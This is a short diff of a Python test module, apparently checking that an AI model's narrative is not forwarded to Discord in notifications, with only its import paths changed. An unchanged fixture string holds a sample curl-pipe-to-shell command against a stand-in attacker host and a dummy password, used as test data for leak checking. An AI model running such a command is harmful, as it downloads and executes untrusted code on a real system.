@@ -1,9 +1,9 @@
 """E: naratiunea modelului nu pleaca pe Discord (pointer, nu telemetrie). Fara retea."""
 from __future__ import annotations
 
-import notify
-from escalation import EscalationDecision
-from schemas import ActionType, Classification, EscalationReason, Verdict
+from elasticlab.ops import notify
+from elasticlab.core.escalation import EscalationDecision
+from elasticlab.contracts.schemas import ActionType, Classification, EscalationReason, Verdict
 
 SECRET = "www-data a rulat: bash -c 'curl http://evil.example/x.sh | sh' PAROLA=hunter2"
 
